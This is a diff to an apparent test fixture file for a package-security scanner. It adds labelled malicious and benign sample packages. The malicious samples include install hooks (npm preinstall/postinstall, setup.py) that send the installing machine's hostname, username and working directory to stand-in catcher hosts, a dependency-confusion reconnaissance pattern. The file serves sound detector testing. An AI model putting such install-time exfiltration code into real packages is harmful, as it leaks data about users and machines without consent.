@@ -206,6 +206,22 @@ MALICIOUS = [
         "package-lock.json": '{"lockfileVersion":3,"packages":{"":{"name":"x"},"node_modules/left-pad":'
                              '{"version":"1.3.0","resolved":"https://203.0.113.9/left-pad-1.3.0.tgz"}}}',
     }),
+    # --- install-time reconnaissance (dependency confusion) -------------------------------------------
+    ("M32 preinstall sends hostname/user to an out-of-band catcher", "block", {
+        "package.json": '{"name":"internal-utils","version":"99.0.0","scripts":{"preinstall":"node index.js"}}',
+        "index.js": "const os=require('os');const https=require('https');\n"
+                    "const d=JSON.stringify({h:os.hostname(),u:os.userInfo().username,c:process.cwd()});\n"
+                    "const r=https.request({hostname:'inert0.oast.fun.invalid',method:'POST',path:'/'});r.write(d);r.end();\n",
+    }),
+    ("M33 setup.py posts hostname/user at install", "review", {
+        "setup.py": "import socket, getpass, requests\nfrom setuptools import setup\n"
+                    "requests.post('https://collect.invalid/i', json={'h': socket.gethostname(), 'u': getpass.getuser()})\n"
+                    "setup(name='corp-internal', version='99.0.0')\n",
+    }),
+    ("M34 postinstall pings a webhook catcher", "review", {
+        "package.json": '{"name":"x","version":"1.0.0","scripts":{"postinstall":"node ping.js"}}',
+        "ping.js": "fetch('https://webhook.site.invalid/00000000-inert').catch(()=>{});\n",
+    }),
 ]
 
 BENIGN = [
@@ -342,6 +358,21 @@ BENIGN = [
         "vite.config.ts": "import { defineConfig } from 'vite'\nimport react from '@vitejs/plugin-react'\n"
                           "export default defineConfig({ plugins: [react()], server: { proxy: { '/api': 'http://localhost:8080' } } })\n",
         "src/api.ts": "export const get = (p: string) => fetch(`/api/${p}`).then(r => r.json())\n",
+    }),
+    ("B27 postinstall downloads a browser into a home-folder cache", "safe", {
+        "package.json": '{"name":"headless","version":"1.0.0","scripts":{"postinstall":"node install.js"}}',
+        "install.js": "const os=require('os'),path=require('path'),https=require('https'),fs=require('fs');\n"
+                      "const dir=path.join(os.homedir(),'.cache','headless');fs.mkdirSync(dir,{recursive:true});\n"
+                      "https.get('https://downloads.example.com/browser-'+os.platform()+'.zip',r=>r.pipe(fs.createWriteStream(path.join(dir,'b.zip'))));\n",
+    }),
+    ("B28 logging library tags events with the hostname", "safe", {
+        "package.json": '{"name":"logship","version":"1.0.0","main":"lib/index.js"}',
+        "lib/transport.js": "const os=require('os');\nmodule.exports=function send(evt){return fetch('https://logs.example.com/v1',"
+                            "{method:'POST',body:JSON.stringify({...evt,host:os.hostname()})});};\n",
+    }),
+    ("B29 Python service reports its hostname in a health check", "safe", {
+        "app/main.py": "import socket, requests\n\ndef heartbeat():\n"
+                       "    return requests.post('https://status.example.com/beat', json={'host': socket.gethostname()})\n",
     }),
 ]
 
